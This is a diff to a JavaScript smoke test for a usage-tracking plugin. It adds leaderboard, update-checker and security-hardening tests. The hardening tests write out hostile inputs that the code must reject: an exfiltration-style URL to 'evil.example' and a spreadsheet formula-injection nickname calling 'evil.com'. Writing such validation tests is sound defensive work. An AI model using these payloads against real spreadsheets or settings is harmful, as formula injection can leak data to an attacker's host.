@@ -121,6 +121,25 @@ async function main() {
       ANTIGRAVITY_BRAIN_DIR: tmpBrainDir,
       AGY_DISABLE_AUTO_POLL: "1",
       AGY_MOCK_USAGE_JSON: MOCK_USAGE_1,
+      USAGE_LIMITS_MOCK_REMOTE_MANIFEST: JSON.stringify({ name: "usage-limits", version: "1.2.0" }),
+      USAGE_LIMITS_LEADERBOARD_URL: "https://script.google.com/macros/s/mock/exec",
+      USAGE_LIMITS_MOCK_LEADERBOARD_GET: JSON.stringify({
+        ok: true,
+        sort: "usd7d",
+        totalParticipants: 2,
+        generatedAt: new Date().toISOString(),
+        items: [
+          { rank: 1, nickname: "Alice", usd7d: 42.5, usdAll: 120.0, tokens7d: 85_000_000, tokensAll: 220_000_000, cacheHitPct: 91.2, topModel: "Gemini 4 Neon", isMe: false },
+          { rank: 2, nickname: "Bob", usd7d: 18.2, usdAll: 65.0, tokens7d: 32_000_000, tokensAll: 110_000_000, cacheHitPct: 84.0, topModel: "Claude Sonnet", isMe: true },
+        ],
+        me: { rank: 2, nickname: "Bob", usd7d: 18.2, usdAll: 65.0, isMe: true },
+      }),
+      USAGE_LIMITS_MOCK_LEADERBOARD_POST: JSON.stringify({
+        ok: true,
+        saved: true,
+        totalParticipants: 2,
+        me: { rank: 2, nickname: "Bob", usd7d: 18.2, usdAll: 65.0, isMe: true },
+      }),
     },
   });
 
@@ -140,7 +159,15 @@ async function main() {
       .sort();
     assert.deepEqual(epTypes, ["aux_pane", "global"], "Must declare aux_pane and global entrypoints");
 
-    for (const appOnly of ["get_usage_snapshot", "refresh_quota_now", "update_usage_settings"]) {
+    for (const appOnly of [
+      "get_usage_snapshot",
+      "refresh_quota_now",
+      "update_usage_settings",
+      "check_plugin_updates",
+      "get_leaderboard",
+      "submit_leaderboard",
+      "delete_leaderboard_entry",
+    ]) {
       const t = byName.get(appOnly);
       assert.ok(t, `${appOnly} must exist`);
       assert.deepEqual(t._meta?.ui?.visibility, ["app"], `${appOnly} must be app-only`);
@@ -211,6 +238,55 @@ async function main() {
     assert.equal(persisted.customPrices["gemini-4-neon"].input, 3.5);
     const historyFile = await fs.readFile(path.join(tmpDataDir, "quota-history.jsonl"), "utf8");
     assert.ok(historyFile.trim().split("\n").length === 1);
+
+    // 7. Verify update checker detects newer mocked version (1.2.0 > 1.1.0)
+    const updRes = await client.callTool({ name: "check_plugin_updates", arguments: { force: true } });
+    assert.equal(updRes.structuredContent?.updateInfo?.status, "ok");
+    assert.equal(updRes.structuredContent?.updateInfo?.latestVersion, "1.2.0");
+    assert.equal(updRes.structuredContent?.updateInfo?.updateAvailable, true);
+
+    // 8. Verify leaderboard fetch & submit (standardized preview must ignore custom prices!)
+    const lbRes = await client.callTool({ name: "get_leaderboard", arguments: { sort: "usd7d" } });
+    assert.equal(lbRes.structuredContent?.leaderboard?.ok, true);
+    assert.equal(lbRes.structuredContent?.leaderboard?.items?.length, 2);
+    assert.ok(lbRes.structuredContent?.leaderboard?.myPreview?.usd7d > 0);
+    const subRes = await client.callTool({
+      name: "submit_leaderboard",
+      arguments: { nickname: "Tester", sort: "usd7d" },
+    });
+    assert.equal(subRes.structuredContent?.ok, true);
+    assert.equal(subRes.structuredContent?.me?.rank, 2);
+
+    // 9. Security hardening tests: SSRF URL rejection + formula/link nickname rejection + docs CSP
+    const badUrlRes = await client.callTool({
+      name: "update_usage_settings",
+      arguments: { leaderboardUrl: "https://evil.example/steal" },
+    });
+    assert.equal(badUrlRes.structuredContent?.settings?.leaderboardUrl, "", "Non-GAS URL must be rejected");
+
+    const goodGasUrl = "https://script.google.com/macros/s/AKfycb1234567890abcdefghij12345/exec";
+    const goodUrlRes = await client.callTool({
+      name: "update_usage_settings",
+      arguments: { leaderboardUrl: goodGasUrl },
+    });
+    assert.equal(goodUrlRes.structuredContent?.settings?.leaderboardUrl, goodGasUrl, "Valid GAS URL must be accepted");
+
+    const badFormulaRes = await client.callTool({
+      name: "submit_leaderboard",
+      arguments: { nickname: "=IMPORTDATA(\"http://evil.com\")", sort: "usd7d" },
+    });
+    assert.equal(badFormulaRes.structuredContent?.ok, false, "Formula nickname must be rejected");
+
+    const badLinkRes = await client.callTool({
+      name: "submit_leaderboard",
+      arguments: { nickname: "visit t.me/spam", sort: "usd7d" },
+    });
+    assert.equal(badLinkRes.structuredContent?.ok, false, "Link in nickname must be rejected");
+
+    const docsHtml = await fs.readFile(path.join(ROOT, "docs", "index.html"), "utf8");
+    assert.ok(docsHtml.includes("Content-Security-Policy"), "docs/index.html must include CSP meta");
+    assert.ok(docsHtml.includes("no-referrer"), "docs/index.html must include no-referrer");
+    assert.ok(docsHtml.includes("GAS_EXEC_RE"), "docs/index.html must validate ?api= against GAS regex");
 
     console.log(
       `[PASS] usage-limits smoke test: 5h=$${sc.kpis.last5h.usd.toFixed(3)}, period=$${sc.kpis.period.usd.toFixed(3)}, ` +
